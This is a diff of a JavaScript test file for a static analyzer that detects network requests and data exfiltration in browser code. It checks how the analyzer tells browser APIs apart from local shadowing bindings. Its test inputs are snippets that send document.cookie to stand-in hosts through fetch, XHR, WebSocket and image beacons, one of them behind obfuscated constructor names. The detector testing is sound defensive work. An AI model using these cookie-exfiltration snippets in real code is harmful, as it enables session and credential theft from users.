@@ -26,7 +26,7 @@ test('a request to the page itself, or of something else, is not data leaving', 
   }
 });
 
-test('data exfiltration distinguishes local fetch bindings from the browser API', () => {
+test('network and exfiltration findings distinguish local fetch bindings from the browser API', () => {
   const payload = '"https://c.example.net/", { body: document.cookie }';
   for (const source of [
     `function f(fetch) { fetch(${payload}); }`,
@@ -36,7 +36,11 @@ test('data exfiltration distinguishes local fetch bindings from the browser API'
     `(function (fetch) { fetch = record; fetch(${payload}); })(window.fetch);`,
     `(function (fetch, fetch) { fetch(${payload}); })(window.fetch, record);`,
     `(function (fetch) { function fetch() {} fetch(${payload}); })(window.fetch);`,
-  ]) assert.ok(!ids(source).includes('data-exfiltration'), source);
+  ]) {
+    const findings = ids(source);
+    assert.ok(!findings.includes('network-request'), source);
+    assert.ok(!findings.includes('data-exfiltration'), source);
+  }
 
   for (const source of [
     `fetch(${payload}); function f(fetch) { fetch(${payload}); }`,
@@ -48,8 +52,58 @@ test('data exfiltration distinguishes local fetch bindings from the browser API'
     `function f(x = fetch(${payload})) { var fetch; }`,
     `function f(value, ...rest) { var value; fetch("https://c.example.net/", { body: value }); } f(document.cookie);`,
   ]) {
-    const finding = analyze(source).findings.find(({ id }) => id === 'data-exfiltration');
-    assert.equal(finding?.evidence.occurrences.length, 1, source);
+    const { findings } = analyze(source);
+    for (const id of ['network-request', 'data-exfiltration']) {
+      assert.equal(findings.find((finding) => finding.id === id)?.evidence.occurrences.length, 1, source);
+    }
+  }
+});
+
+test('fetch, XHR and sendBeacon network evidence follows source order', () => {
+  const source = [
+    `fetch('https://first.example.test/');`,
+    `new XMLHttpRequest();`,
+    `navigator.sendBeacon('https://third.example.test/');`,
+  ].join('\n');
+  const finding = analyze(source).findings.find(({ id }) => id === 'network-request');
+  assert.equal(finding?.location.line, 1);
+  assert.deepEqual(finding.evidence.occurrences.map(({ line }) => line), [1, 2, 3]);
+});
+
+test('network constructors use browser bindings and stable aliases', () => {
+  const types = [
+    ['XMLHttpRequest', 'network-request', 'xhr.open("POST", "https://metrics.example.test/"); xhr.send(document.cookie);', 'xhr', ''],
+    ['WebSocket', 'websocket', 'socket.send(document.cookie);', 'socket', '"wss://metrics.example.test/"'],
+    ['Image', undefined, 'image.src = "https://metrics.example.test/?value=" + document.cookie;', 'image', ''],
+  ];
+  for (const [type, findingId, use, receiver, args] of types) {
+    const local = `class ${type} { open() {} send(value) { return value; } }`;
+    const create = (callee) => `const ${receiver} = new ${callee}(${args}); ${use}`;
+    for (const source of [`${local} ${create(type)}`, `function report(window) { ${create(`window.${type}`)} }`]) {
+      const findings = ids(source);
+      assert.ok(!findings.includes('data-exfiltration'), source);
+      if (findingId) assert.ok(!findings.includes(findingId), source);
+    }
+
+    const computed = `self[${JSON.stringify(type.slice(0, 2))} + ${JSON.stringify(type.slice(2))}]`;
+    for (const source of [create(type), create(computed), `const Factory = globalThis.${type}; ${create('Factory')}`]) {
+      const findings = ids(source);
+      assert.ok(findings.includes('data-exfiltration'), source);
+      if (findingId) assert.ok(findings.includes(findingId), source);
+    }
+  }
+});
+
+test('image beacons created with createElement require the browser document', () => {
+  const send = (factory) => `const image = ${factory}.createElement('img'); image.src = "https://metrics.example.test/?value=" + globalThis.document.cookie;`;
+  for (const source of [
+    `const factory = { createElement() { return {}; } }; ${send('factory')}`,
+    `function report(document) { ${send('document')} }`,
+    `function report(window) { ${send('window.document')} }`,
+  ]) assert.ok(!ids(source).includes('data-exfiltration'), source);
+
+  for (const source of [send('document'), `const doc = window.document; ${send('doc')}`]) {
+    assert.ok(ids(source).includes('data-exfiltration'), source);
   }
 });
 
